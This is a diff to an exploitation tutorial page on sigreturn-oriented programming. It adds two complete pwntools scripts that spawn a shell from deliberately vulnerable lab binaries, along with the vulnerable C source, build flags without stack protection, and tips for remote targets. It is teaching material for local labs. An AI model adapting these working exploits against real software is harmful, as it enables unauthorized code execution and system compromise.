@@ -105,11 +105,140 @@
 <span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>              <span class="c1"># Successful execve never returns to this stack.</span>
 </code></pre></div>
 
-<p>Run the complete exploit:</p>
-<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>labs/exploits/srop.py
+<h3 id="full-pwntools-implementation">Full pwntools implementation<a class="headerlink" href="#full-pwntools-implementation" title="Permanent link">&para;</a></h3>
+<p><code>context.binary</code> selects the amd64 frame layout. <code>constants.SYS_execve</code> and <code>constants.SYS_rt_sigreturn</code> provide syscall numbers, <code>bytes(frame)</code> serializes the frame into the kernel's expected format, and <code>flat</code> packs everything into the overflow.</p>
+<p>Build the lab, then run this complete script or <code>labs/exploits/srop.py</code>:</p>
+<div class="highlight"><pre><span></span><code>make<span class="w"> </span>-C<span class="w"> </span>labs<span class="w"> </span>bin/srop
 </code></pre></div>
 
-<p>It prints <code>SROP_OK</code> through the resulting shell. The 0.2-second delay between the initial payload and the 15-byte write keeps two reads distinct for this pipe-based lab.</p>
+<div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/srop&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">pop_rax</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">pop_rax_ret</span>
+<span class="n">syscall</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">syscall_ret</span>
+
+<span class="n">frame</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">binsh</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>  <span class="c1"># Successful execve does not return to the old stack.</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
+    <span class="mh">0x80</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">pop_rax</span><span class="p">,</span>
+        <span class="mi">0</span><span class="p">,</span>          <span class="c1"># First syscall: read(0, old RSI, old RDX).</span>
+        <span class="n">syscall</span><span class="p">,</span>
+        <span class="n">syscall</span><span class="p">,</span>    <span class="c1"># After a 15-byte read, RAX=15: rt_sigreturn.</span>
+        <span class="nb">bytes</span><span class="p">(</span><span class="n">frame</span><span class="p">),</span>
+    <span class="p">]</span>
+<span class="p">})</span>
+
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;SROP input:&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">sleep</span><span class="p">(</span><span class="mf">0.2</span><span class="p">)</span>             <span class="c1"># Keep the two pipe reads separate.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">15</span><span class="p">)</span>      <span class="c1"># read returns 15, selecting rt_sigreturn.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;echo SROP_OK; exit&#39;</span><span class="p">)</span>
+
+<span class="n">output</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">3</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">&#39;&#39;</span><span class="p">)</span>
+<span class="k">assert</span> <span class="sa">b</span><span class="s1">&#39;SROP_OK&#39;</span> <span class="ow">in</span> <span class="n">output</span>
+</code></pre></div>
+
+<p>The first read overflow returns to <code>pop_rax</code>. The next <code>syscall</code> performs a second read; its 15-byte result selects <code>rt_sigreturn</code>. The second <code>syscall</code> then loads <code>frame</code>, whose restored <code>RIP</code> reaches the same syscall instruction with <code>RAX=SYS_execve</code>.</p>
+<h3 id="chaining-two-sigreturns-with-a-c-target">Chaining two sigreturns with a C target<a class="headerlink" href="#chaining-two-sigreturns-with-a-c-target" title="Permanent link">&para;</a></h3>
+<p>The next binary has only one custom gadget and no embedded <code>/bin/sh</code> string. The first frame reads a second payload into a known writable address; the second frame executes the string staged there.</p>
+<div class="highlight"><pre><span></span><code><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;unistd.h&gt;</span>
+
+<span class="kt">int</span><span class="w"> </span><span class="nf">gadget</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">asm</span><span class="p">(</span><span class="s">&quot;pop %rax; syscall; ret&quot;</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">16</span><span class="p">];</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mi">1024</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>Compile on x86-64:</p>
+<div class="highlight"><pre><span></span><code>gcc<span class="w"> </span>-o<span class="w"> </span>srop<span class="w"> </span>srop.c<span class="w"> </span>-fno-stack-protector<span class="w"> </span>-no-pie
+</code></pre></div>
+
+<p>The following is a complete local exploit. It does not use libc symbols or addresses:</p>
+<div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./srop&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+
+<span class="c1"># Do not use elf.sym.gadget: that points to the compiler-generated prologue.</span>
+<span class="n">sigreturn</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rax&#39;</span><span class="p">,</span> <span class="s1">&#39;syscall&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">syscall_ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;syscall&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+
+<span class="n">stage</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">bss</span><span class="p">()</span>
+<span class="n">bin_sh</span> <span class="o">=</span> <span class="n">stage</span> <span class="o">+</span> <span class="mh">0x100</span>
+<span class="n">fake_stack</span> <span class="o">=</span> <span class="n">stage</span> <span class="o">+</span> <span class="mh">0x800</span>
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">24</span>  <span class="c1"># 16-byte buf + saved RBP in this unoptimized build.</span>
+
+<span class="c1"># Frame 2 executes the string written by frame 1.</span>
+<span class="n">frame2</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">bin_sh</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall_ret</span>
+<span class="n">frame2</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="n">fake_stack</span> <span class="o">+</span> <span class="mh">0x100</span>
+
+<span class="c1"># NUL filler is raw input padding; read does not treat it as a terminator.</span>
+<span class="c1"># At fake_stack, ret enters another trigger and loads frame 2.</span>
+<span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
+    <span class="mh">0x100</span><span class="p">:</span> <span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">,</span>
+    <span class="mh">0x800</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">sigreturn</span><span class="p">,</span>
+        <span class="n">constants</span><span class="o">.</span><span class="n">SYS_rt_sigreturn</span><span class="p">,</span>
+        <span class="nb">bytes</span><span class="p">(</span><span class="n">frame2</span><span class="p">),</span>
+    <span class="p">],</span>
+<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="c1"># Frame 1 stages all of stage2 in known writable memory.</span>
+<span class="n">frame1</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_read</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="n">stage</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall_ret</span>
+<span class="n">frame1</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="n">fake_stack</span>
+
+<span class="n">stage1</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
+    <span class="n">offset</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">sigreturn</span><span class="p">,</span>
+        <span class="n">constants</span><span class="o">.</span><span class="n">SYS_rt_sigreturn</span><span class="p">,</span>
+        <span class="nb">bytes</span><span class="p">(</span><span class="n">frame1</span><span class="p">),</span>
+    <span class="p">]</span>
+<span class="p">})</span>
+
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage1</span><span class="p">)</span>         <span class="c1"># Satisfy main&#39;s original stack read.</span>
+<span class="n">sleep</span><span class="p">(</span><span class="mf">0.2</span><span class="p">)</span>             <span class="c1"># Do not let that read consume part of stage2.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span>         <span class="c1"># frame1&#39;s read copies this into .bss.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;echo SROP_OK; exit&#39;</span><span class="p">)</span>
+
+<span class="n">output</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">3</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">&#39;&#39;</span><span class="p">)</span>
+<span class="k">assert</span> <span class="sa">b</span><span class="s1">&#39;SROP_OK&#39;</span> <span class="ow">in</span> <span class="n">output</span>
+</code></pre></div>
+
+<p>The two-frame connection is:</p>
+<ol>
+<li>The overflow uses <code>sigreturn</code> with <code>RAX=15</code> to load frame 1.</li>
+<li>Frame 1 performs <code>read(0, stage, len(stage2))</code>. Its restored <code>RSP=fake_stack</code> pivots the stack into <code>.bss</code>.</li>
+<li>After <code>read</code>, <code>syscall_ret</code>'s <code>ret</code> reads <code>sigreturn</code> from <code>fake_stack</code>. The trigger sets <code>RAX=15</code> and loads frame 2.</li>
+<li>Frame 2 sets <code>RDI=bin_sh</code> and <code>RAX=SYS_execve</code>, then executes <code>/bin/sh</code>.</li>
+</ol>
+<p>The <code>0x100</code> and <code>0x800</code> offsets are layout choices, not constants required by SROP. Keep the structures separate and confirm that the entire region is writable with pwndbg's <code>vmmap</code>. Verify the saved-RIP offset for the actual compiler build. On a remote target, replace the sleep with protocol-based staging when prompts or markers are available.</p>
 <h3 id="when-srop-is-useful">When SROP is useful<a class="headerlink" href="#when-srop-is-useful" title="Permanent link">&para;</a></h3>
 <ul>
 <li>Very few gadgets exist.</li>
@@ -243,6 +372,8 @@ write(1, buffer, n)
 <ul>
 <li><a href="#51-srop-let-the-kernel-restore-every-register">5.1 SROP: let the kernel restore every register</a><ul>
 <li><a href="#why-the-lab-uses-a-second-read">Why the lab uses a second read</a></li>
+<li><a href="#full-pwntools-implementation">Full pwntools implementation</a></li>
+<li><a href="#chaining-two-sigreturns-with-a-c-target">Chaining two sigreturns with a C target</a></li>
 <li><a href="#when-srop-is-useful">When SROP is useful</a></li>
 </ul>
 </li>
